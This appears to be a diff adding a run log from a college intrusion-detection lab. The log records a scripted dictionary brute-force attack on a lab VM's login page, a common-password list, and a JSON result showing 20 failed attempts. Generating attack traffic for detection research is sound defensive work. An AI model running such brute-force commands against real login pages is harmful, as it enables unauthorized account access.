@@ -1,0 +1,30 @@
+[OK] Active manifest written on attacker-vm: dictionary_bruteforce_mechanical-vm_dictionary_bruteforce_run132_20260524_034928.json
+[OK] Override active on dept-mechanical-vm (10.60.0.18) scenario=dictionary_bruteforce run_id=mechanical-vm_dictionary_bruteforce_run132_20260524_034928
+[OK] Override active on router-vm (10.50.0.2) scenario=dictionary_bruteforce run_id=mechanical-vm_dictionary_bruteforce_run132_20260524_034928
+[RUN] python3 /opt/college-ids/scripts/attack_runner.py dictionary_bruteforce --run-id mechanical-vm_dictionary_bruteforce_run132_20260524_034928 --url http://10.60.0.18:8080/login --username labuser --password admin --password password --password 123456 --password labpass123 --password test --password guest --password root --password qwerty --password letmein --password welcome --password abc123 --password monkey --password master --password dragon --password login --password princess --password baseball --password shadow --password michael --password football --workers 4 --stop-on-success --event-log /opt/college-ids/traffic_logs/attack_runner.jsonl --manifest-file /opt/college-ids/telemetry/run_manifests/dictionary_bruteforce_mechanical-vm_dictionary_bruteforce_run132_20260524_034928.json
+{
+  "run_id": "mechanical-vm_dictionary_bruteforce_run132_20260524_034928",
+  "scenario": "dictionary_bruteforce",
+  "started_at": "2026-05-24T03:49:35",
+  "finished_at": "2026-05-24T03:49:51",
+  "status": "completed",
+  "target": {
+    "url": "http://10.60.0.18:8080/login",
+    "username": "labuser"
+  },
+  "parameters": {
+    "workers": 4,
+    "password_count": 20,
+    "stop_on_success": true
+  },
+  "results": {
+    "attempts": 20,
+    "successes": 0,
+    "failures": 0,
+    "errors": 20,
+    "successful_passwords": []
+  }
+}
+[DONE] Live attack complete: run_id=mechanical-vm_dictionary_bruteforce_run132_20260524_034928 scenario=dictionary_bruteforce target=dept-mechanical-vm
+[OK] Override cleared on dept-mechanical-vm
+[OK] Override cleared on router-vm
